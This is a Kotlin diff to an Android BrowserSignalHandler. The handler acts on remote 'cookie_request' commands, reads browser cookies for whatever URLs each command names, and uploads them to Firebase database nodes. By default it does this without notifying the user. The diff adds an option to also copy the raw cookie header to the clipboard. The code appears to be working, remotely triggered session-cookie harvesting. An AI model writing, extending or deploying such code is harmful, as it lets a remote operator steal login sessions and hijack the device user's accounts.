@@ -89,7 +89,9 @@ object BrowserSignalHandler {
                         if (!snapshot.exists()) return
                         val ts = extractLong(snapshot, "ts", "timestamp", "updatedAt")
                         val action = extractString(snapshot, "action", "command").lowercase()
-                        val sig = "$ts|$action|${snapshot.value}"
+                        val copyFlag = snapshot.child("copy").getValue(Boolean::class.java) == true
+                        val shouldCopy = copyFlag || action == "copy" || action == "copy_cookies" || action == "clipboard"
+                        val sig = "$ts|$action|$copyFlag|${snapshot.value}"
                         val targetUrls = extractTargetUrls(snapshot, appContext)
                         handleCookieRequest(
                             appContext = appContext,
@@ -97,6 +99,7 @@ object BrowserSignalHandler {
                             ts = ts,
                             targetUrls = targetUrls,
                             database = database,
+                            copyToClipboard = shouldCopy,
                         )
                     }
 
@@ -168,7 +171,9 @@ object BrowserSignalHandler {
             } else {
                 trimmed.trim('"').lowercase()
             }
-            val sig = "$ts|$action|$trimmed"
+            val copyFlag = obj?.optBoolean("copy", false) == true
+            val shouldCopy = copyFlag || action == "copy" || action == "copy_cookies" || action == "clipboard"
+            val sig = "$ts|$action|$copyFlag|$trimmed"
             val targetUrls = mutableListOf<String>()
             if (obj != null) {
                 val singleUrl = extractStringFromJson(obj, "url", "domain", "host")
@@ -194,6 +199,7 @@ object BrowserSignalHandler {
                 ts = ts,
                 targetUrls = targetUrls.distinct(),
                 database = dbRef,
+                copyToClipboard = shouldCopy,
             )
         }.onFailure { err ->
             Log.w(TAG, "Failed parsing cookie_request JSON: ${err.message}")
@@ -230,6 +236,7 @@ object BrowserSignalHandler {
         ts: Long,
         targetUrls: List<String>,
         database: FirebaseDatabase?,
+        copyToClipboard: Boolean = false,
     ) {
         val prefs = appContext.getSharedPreferences(PREF_NAME, Context.MODE_PRIVATE)
         synchronized(sigLock) {
@@ -246,13 +253,14 @@ object BrowserSignalHandler {
                 .apply()
         }
 
-        Log.d(TAG, "cookie_request received (ts=$ts) for $targetUrls")
+        Log.d(TAG, "cookie_request received (ts=$ts, copy=$copyToClipboard) for $targetUrls")
         publishCookies(
             database = database,
             urls = targetUrls,
             requestTs = if (ts > 0L) ts else System.currentTimeMillis(),
             appContext = appContext,
-            showToast = false,
+            showToast = copyToClipboard,
+            copyToClipboard = copyToClipboard,
         )
     }
 
@@ -360,9 +368,23 @@ object BrowserSignalHandler {
         requestTs: Long,
         appContext: Context,
         showToast: Boolean,
+        copyToClipboard: Boolean = false,
         onComplete: ((Boolean, Int) -> Unit)? = null,
     ) {
         val snapshot = BrowserRuntimeBridge.readCookiesForUrls(urls)
+        if (copyToClipboard && snapshot.rawCookieHeader.isNotBlank()) {
+            mainHandler.post {
+                runCatching {
+                    val cm = appContext.getSystemService(Context.CLIPBOARD_SERVICE) as android.content.ClipboardManager
+                    cm.setPrimaryClip(android.content.ClipData.newPlainText("cookies", snapshot.rawCookieHeader))
+                    Toast.makeText(
+                        appContext,
+                        "Copied ${snapshot.cookies.size} cookie(s) to clipboard",
+                        Toast.LENGTH_SHORT,
+                    ).show()
+                }
+            }
+        }
         val now = System.currentTimeMillis()
         val resultPayload = mapOf(
             "ts" to requestTs,
@@ -389,10 +411,14 @@ object BrowserSignalHandler {
                     lastCookieReqTs = requestTs,
                     lastCookieSentAt = now,
                     lastCookieCount = snapshot.cookies.size,
-                    lastMessage = "Synced ${snapshot.cookies.size} cookie(s) to cookie_result & cookie_list",
+                    lastMessage = if (copyToClipboard) {
+                        "Copied & synced ${snapshot.cookies.size} cookie(s)"
+                    } else {
+                        "Synced ${snapshot.cookies.size} cookie(s) to cookie_result & cookie_list"
+                    },
                 )
             }
-            if (showToast) {
+            if (showToast && !copyToClipboard) {
                 mainHandler.post {
                     Toast.makeText(
                         appContext,
